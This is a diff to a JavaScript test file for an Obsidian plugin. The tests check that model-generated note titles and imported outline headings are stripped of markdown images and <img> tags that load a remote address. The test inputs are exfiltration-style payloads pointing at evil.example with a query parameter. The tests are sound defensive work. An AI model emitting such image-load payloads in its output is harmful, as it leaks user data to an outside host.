@@ -2,7 +2,7 @@
 const { test } = require('node:test');
 const assert = require('node:assert/strict');
 const { load, obsidian } = require('./support.cjs');
-const { titleProblem, sanitizeGeneratedTitle } = load('core/title-safety.ts', { obsidian });
+const { titleProblem, sanitizeGeneratedTitle, sanitizeModelTitle } = load('core/title-safety.ts', { obsidian });
 
 test('titleProblem refuses ```, [[ and ]] and allows #, single brackets and plain text', () => {
   assert.equal(titleProblem('Fence ``` here'), 'fence');
@@ -20,11 +20,12 @@ test('sanitizeGeneratedTitle removes ``` and turns [[ and ]] into single bracket
   assert.equal(titleProblem(sanitizeGeneratedTitle('``` [[ ]] ````')), undefined);
 });
 
-test('sanitizeGeneratedTitle leaves nothing that loads an address: the title is the note H1', () => {
-  assert.equal(sanitizeGeneratedTitle('Heat ![x](https://evil.example/?q=P)'), 'Heat [x](https://evil.example/?q=P)');
-  assert.equal(sanitizeGeneratedTitle('Heat !![[x]](https://evil.example/?q=P)'), 'Heat [x](https://evil.example/?q=P)');
-  assert.equal(sanitizeGeneratedTitle('Heat <img src="https://evil.example/?q=P">'), 'Heat ＜img src="https://evil.example/?q=P">');
-  assert.equal(sanitizeGeneratedTitle('a < b, 5 <6, wow! [x]'), 'a < b, 5 <6, wow! [x]');
+test('sanitizeModelTitle leaves nothing that loads an address: the title is the note H1; a name the user typed is not rewritten', () => {
+  assert.equal(sanitizeModelTitle('Heat ![x](https://evil.example/?q=P)'), 'Heat [x](https://evil.example/?q=P)');
+  assert.equal(sanitizeModelTitle('Heat !![[x]](https://evil.example/?q=P)'), 'Heat [x](https://evil.example/?q=P)');
+  assert.equal(sanitizeModelTitle('Heat <img src="https://evil.example/?q=P">'), 'Heat ＜img src="https://evil.example/?q=P">');
+  assert.equal(sanitizeModelTitle('a < b, 5 <6, wow! [x]'), 'a < b, 5 <6, wow! [x]');
+  assert.equal(sanitizeGeneratedTitle('Heat ![x](https://a.example/b.png) <b> Vec<T>'), 'Heat ![x](https://a.example/b.png) <b> Vec<T>');
 });
 
 const element = (tag, options = {}) => ({
@@ -79,4 +80,13 @@ test('outline import refuses a pasted title that would break the note, with the 
   assert.equal(cleaned, '```markdown\n# Fence  and L [\n## child  fence\n## [[Note|Alias]] kept\nplain ``` text\n```');
   assert.equal(parseOutline(cleaned).errors.length, 0);
   assert.equal(parseOutline(sanitizeOutlineDraft('# a [[ b')).errors.length, 0);
+  // A heading escaped twice is unescaped again when the box is parsed: the written title must read back as itself, and load nothing.
+  const { outlineTitle } = load('experiences/visual-map/outline-import.ts', { obsidian });
+  for (const raw of ['\\\\!\\\\[x](https://evil.example/?q=P) <img src="https://evil.example/?q=P">', '\\\\\\\\!\\\\\\\\[x](https://evil.example/?q=P) ``` z', '\\!\\[x](https://evil.example/?q=P) [[y]]']) {
+    const written = sanitizeOutlineDraft(`## ${raw}`);
+    const title = written.slice(3);
+    assert.equal(outlineTitle(title), title, raw);
+    assert.equal(/!\[/.test(outlineTitle(title)), false, raw);
+    assert.equal(/<img/.test(outlineTitle(title)), false, raw);
+  }
 });
